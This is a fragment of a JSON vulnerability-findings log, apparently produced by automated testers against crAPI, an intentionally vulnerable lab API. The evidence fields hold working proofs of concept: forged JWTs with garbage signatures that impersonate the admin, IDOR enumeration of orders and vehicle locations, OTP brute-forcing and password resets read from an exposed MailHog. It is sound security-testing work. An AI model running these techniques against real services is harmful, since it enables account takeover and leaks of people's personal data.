+  "evidence": "{\"by\": \"work#3\", \"poc\": \"POST /identity/api/auth/login registered+wrong-password -> {\\\"token\\\":null,\\\"type\\\":\\\"\\\",\\\"message\\\":\\\"Invalid Credentials\\\",\\\"mfaRequired\\\":false}; unregistered -> {\\\"token\\\":null,\\\"type\\\":\\\"\\\",\\\"message\\\":\\\"Given Email is not registered! \\\",\\\"mfaRequired\\\":false}. POST /identity/api/auth/forget-password unregistered -> {\\\"message\\\":\\\"Given Email is not registered! nouser_zz9@example.com\\\",\\\"status\\\":404}; registered -> {\\\"message\\\":\\\"OTP Sent on the provided email, att10_1796757634@example.com\\\",\\\"status\\\":200}.\"}",
+  "ts": "2026-12-08T19:21:58Z"
+ },
+ {
+  "id": "35",
+  "vulnclass": "Broken Authentication / Missing rate limiting on OTP (account recovery)",
+  "severity": "medium",
+  "status": "pending",
+  "summary": "crAPI password-reset OTP is a 4-digit numeric code with no attempt limit/lockout on POST /identity/api/auth/v3/check-otp; unlimited wrong guesses are accepted and a valid OTP still verifies afterwards, enabling brute-force account recovery.",
+  "evidence": "{\"by\": \"work#3\", \"poc\": \"Wrong OTP attempts: otp=1111/0001..0005 each returned HTTP 500 {\\\"message\\\":\\\"Invalid OTP! Please try again..\\\",\\\"status\\\":500} with no throttling. After 5 consecutive failures, the correct 4-digit OTP (e.g. 4484) submitted to POST /identity/api/auth/v3/check-otp returned {\\\"message\\\":\\\"OTP verified\\\",\\\"status\\\":200}. OTP space is 0000-9999 (4 digits, from email body 'Your one time generated otp is: 0032').\"}",
+  "ts": "2026-12-08T19:21:58Z"
+ },
+ {
+  "id": "34",
+  "vulnclass": "Excessive Data Exposure / Sensitive Data Exposure (MailHog exposed)",
+  "severity": "high",
+  "status": "pending",
+  "summary": "MailHog mail UI/API is publicly exposed on http://HOST_GW:9809/mailhog/, disclosing all outgoing crAPI emails including plaintext password-reset OTPs, enabling full account takeover via password reset.",
+  "evidence": "{\"by\": \"work#3\", \"poc\": \"GET http://HOST_GW:9809/mailhog/ -> HTTP 200. GET 'http://HOST_GW:9809/mailhog/api/v2/search?kind=to&query=att10_1796757634@example.com' returned {\\\"total\\\":2,\\\"count\\\":2,...\\\"Subject\\\":[\\\"crAPI OTP\\\"],...,\\\"Your one time generated otp is: 0032\\\"}. That OTP was then submitted to POST /identity/api/auth/v3/check-otp {\\\"email\\\":\\\"...\\\",\\\"otp\\\":\\\"0032\\\",\\\"password\\\":\\\"NewPassw0rd!\\\"} -> {\\\"message\\\":\\\"OTP verified\\\",\\\"status\\\":200} and login with the new password succeeded (token returned). Attacker reads victim OTP from MailHog and resets victim password.\"}",
+  "ts": "2026-12-08T19:21:56Z"
+ },
+ {
+  "id": "24",
+  "vulnclass": "IDOR",
+  "severity": "high",
+  "status": "pending",
+  "summary": "Broken object-level authorization on the mechanic/workshop service-request endpoints: any authenticated user can read any other user's service request / mechanic report by numeric id (GET /workshop/api/mechanic/service_request/{id}) and by VIN (GET /workshop/api/merchant/service_requests/{vin}). The response leaks the victim's VIN, owner email, owner phone number, problem description, mechanic assignment and status. Neither endpoint enforces ownership or a mechanic role.",
+  "evidence": "{\"by\": \"work#2\", \"poc\": \"As attacker account A (tok207@example.com, owns no service requests — GET .../mechanic/service_requests returns empty for A):\\ncurl -s \\\"http://HOST_GW:9809/workshop/api/mechanic/service_request/1\\\" -H \\\"Authorization: Bearer $A\\\"\\n-> 200 {\\\"id\\\":1,\\\"mechanic\\\":{\\\"id\\\":2,\\\"mechanic_code\\\":\\\"TRAC_JME\\\",\\\"user\\\":{\\\"email\\\":\\\"james@example.com\\\"}},\\\"vehicle\\\":{\\\"id\\\":2,\\\"vin\\\":\\\"8VAUI03PRUQ686911\\\",\\\"owner\\\":{\\\"email\\\":\\\"pogba006@example.com\\\",\\\"number\\\":\\\"9876570006\\\"}},\\\"problem_details\\\":\\\"My car MG Motor - Hector Plus is having issues.\\\\nCan you give me a call on my mobile 9876570006,\\\\nOr send me an email at pogba006@example.com ...\\\",\\\"status\\\":\\\"cancelled\\\"}\\nEnumerating ids 1..5 as A returned other users' reports:\\n1 8VAUI03PRUQ686911 pogba006@example.com 9876570006 cancelled\\n2 7ECOX34KJTV359804 adam007@example.com 9876895423 pending\\n3 8VAUI03PRUQ686911 pogba006@example.com 9876570006 cancelled\\n4 7ECOX34KJTV359804 adam007@example.com 9876895423 completed\\n5 0NKPZ09IHOP508673 robot001@example.com 9876570001 completed\\nBy VIN, also as A: curl \\\"http://HOST_GW:9809/workshop/api/merchant/service_requests/0NKPZ09IHOP508673\\\" -> 200 leaking robot001@example.com / 9876570001.\"}",
+  "ts": "2026-12-08T19:19:36Z"
+ },
+ {
+  "id": "23",
+  "vulnclass": "IDOR",
+  "severity": "high",
+  "status": "pending",
+  "summary": "Broken object-level authorization on GET /identity/api/v2/vehicle/{carId}/location: any authenticated user can read any vehicle's current GPS location plus the owner's full name and email by supplying another user's vehicle UUID. The UUIDs are exposed in community forum posts, so an external attacker can correlate a victim and track their real-time location without owning or sharing the vehicle.",
+  "evidence": "{\"by\": \"work#2\", \"poc\": \"As attacker account A (tok207@example.com), no ownership of these vehicles, requesting other users' vehicle locations:\\ncurl -s \\\"http://HOST_GW:9809/identity/api/v2/vehicle/4bae9968-ec7f-4de3-a3a0-ba1b2ab5e5e5/location\\\" -H \\\"Authorization: Bearer $A\\\"\\n-> 200 {\\\"carId\\\":\\\"4bae9968-ec7f-4de3-a3a0-ba1b2ab5e5e5\\\",\\\"vehicleLocation\\\":{\\\"id\\\":3,\\\"latitude\\\":\\\"37.746880\\\",\\\"longitude\\\":\\\"-84.301460\\\"},\\\"fullName\\\":\\\"Robot\\\",\\\"email\\\":\\\"robot001@example.com\\\"}\\ncurl -s \\\"http://HOST_GW:9809/identity/api/v2/vehicle/f89b5f21-7829-45cb-a650-299a61090378/location\\\" -H \\\"Authorization: Bearer $A\\\"\\n-> 200 {\\\"carId\\\":\\\"f89b5f21-7829-45cb-a650-299a61090378\\\",\\\"vehicleLocation\\\":{\\\"id\\\":1,\\\"latitude\\\":\\\"32.778889\\\",\\\"longitude\\\":\\\"-91.919243\\\"},\\\"fullName\\\":\\\"Adam\\\",\\\"email\\\":\\\"adam007@example.com\\\"}\\n\\nVehicle UUIDs are leaked publicly by GET /community/api/v2/community/posts/recent (author.vehicleid for robot001, pogba006, adam007).\"}",
+  "ts": "2026-12-08T19:18:42Z"
+ },
+ {
+  "id": "22",
+  "vulnclass": "IDOR",
+  "severity": "high",
+  "status": "pending",
+  "summary": "Broken object-level authorization on GET /workshop/api/shop/orders/{id}: any authenticated user can read any other user's order by incrementing the numeric order id. The response includes the victim's email, phone number, and the payment object (card_owner_name, card_type, card_expiry, masked card_number). An external attacker who registers one account can enumerate all orders (1..N) and harvest every customer's PII and payment metadata, including the admin account's order.",
+  "evidence": "{\"by\": \"work#2\", \"poc\": \"Two attacker accounts A (tok207@example.com, id 8) and B (idor208@example.com, id 10) were registered; B placed order id 6, A placed order id 7.\\nRequest (as account A, reading B's order):\\ncurl -s http://HOST_GW:9809/workshop/api/shop/orders/6 -H \\\"Authorization: Bearer $A\\\"\\nResponse 200:\\n{\\\"order\\\":{\\\"id\\\":6,\\\"user\\\":{\\\"email\\\":\\\"idor208@example.com\\\",\\\"number\\\":\\\"9876543211\\\"},\\\"product\\\":{\\\"id\\\":2,\\\"name\\\":\\\"Wheel\\\",\\\"price\\\":\\\"10.00\\\"},\\\"quantity\\\":1,\\\"status\\\":\\\"delivered\\\",\\\"transaction_id\\\":\\\"2882c962-94a8-42a7-b2b4-eba5816f4715\\\"},\\\"payment\\\":{\\\"transaction_id\\\":\\\"2882c962-94a8-42a7-b2b4-eba5816f4715\\\",\\\"order_id\\\":6,\\\"amount\\\":10,\\\"card_number\\\":\\\"XXXXXXXXXXXX2379\\\",\\\"card_owner_name\\\":\\\"vic\\\",\\\"card_type\\\":\\\"Visa\\\",\\\"card_expiry\\\":\\\"10/2030\\\",\\\"currency\\\":\\\"USD\\\"}}\\n\\nEnumerating as A returned other users' orders too:\\n- order 1 -> adam007@example.com / 9876895423 / card_number XXXXXXXXXXXX9541 / card_owner_name \\\"Adam\\\" / Visa / 12/2027\\n- order 5 -> admin@example.com / 9010203040 / card_number XXXXXXXXXXXX3656 / card_owner_name \\\"Admin\\\" / MasterCard / 10/2029\\n- orders 2,3,4 -> pogba006@example.com, robot001@example.com, test@example.com (200 OK)\\n7 of 7 existing order ids (1-7) returned data; ids 8+ returned HTTP 500.\"}",
+  "ts": "2026-12-08T19:18:26Z"
+ },
+ {
+  "id": "15",
+  "vulnclass": "JWT signature not verified / authentication bypass",
+  "severity": "high",
+  "status": "pending",
+  "summary": "crAPI issues RS256 JWTs, but GET /identity/api/v2/user/dashboard accepts a fully attacker-forged token: the signature is not verified (any non-empty garbage signature passes) and exp is ignored. Because the endpoint trusts the token's `sub` as the identity, an external attacker who knows any victim's email (e.g. admin@example.com) can mint a token and read that user's full profile/credit/video metadata without the private key.",
+  "evidence": "{\"by\": \"work#2\", \"poc\": \"Proof basis: executed-live.\\n\\nLogin (any account):\\nPOST /identity/api/auth/login {\\\"email\\\":\\\"tok207@example.com\\\",\\\"password\\\":\\\"Passw0rd!\\\"} -> {\\\"token\\\":\\\"<JWT><payload>.<sig>\\\",\\\"type\\\":\\\"Bearer\\\",...}\\nOriginal JWT header {\\\"alg\\\":\\\"RS256\\\"}; payload {\\\"sub\\\":\\\"tok207@example.com\\\",\\\"iat\\\":1796756497,\\\"exp\\\":1797361297,\\\"role\\\":\\\"user\\\"}\\n\\nForged token (signature = base64url of 32 zero bytes = 43 'A' chars, NOT a real signature):\\nHEADER  {\\\"alg\\\":\\\"RS256\\\",\\\"typ\\\":\\\"JWT\\\"}\\nPAYLOAD {\\\"sub\\\":\\\"admin@example.com\\\",\\\"iat\\\":1,\\\"exp\\\":9999999999,\\\"role\\\":\\\"user\\\"}\\nTOKEN   <JWT>\\n\\nGET /identity/api/v2/user/dashboard\\nAuthorization: Bearer <JWT>\\n-> HTTP/1.1 200\\n{\\\"id\\\":5,\\\"name\\\":\\\"Admin\\\",\\\"email\\\":\\\"admin@example.com\\\",\\\"number\\\":\\\"9010203040\\\",\\\"picture_url\\\":null,\\\"video_url\\\":\\\"data:image/jpeg;base64,B7HoBfK09fDx0A==\\\",\\\"video_name\\\":\\\"Admin_video\\\",\\\"available_credit\\\":100.0,\\\"video_id\\\":5,\\\"role\\\":\\\"ROLE_ADMIN\\\"}\\n\\nAdditional confirmations:\\n- valid sub + signature replaced by 'Zm9vYmFy' -> 200 (same record) => signature not checked\\n- header alg changed to HS256 / alg=none with trailing dot + garbage sig -> 200 => alg not enforced\\n- forged admin token with exp=1 (already expired) -> 200 => exp not enforced\\n- only an EMPTY signature is rejected; unknown sub -> 404 \\\"Given Email is not registered!\\\"\\n\\nMeasured impact: 1 of 1 non-owned accounts (admin@example.com, id 5) impersonated and its full dashboard record (email, phone number, credit balance, video metadata, role) disclosed. An attacker needs only the victim's email address.\"}",
+  "ts": "2026-12-08T19:04:04Z"
+ }
+]
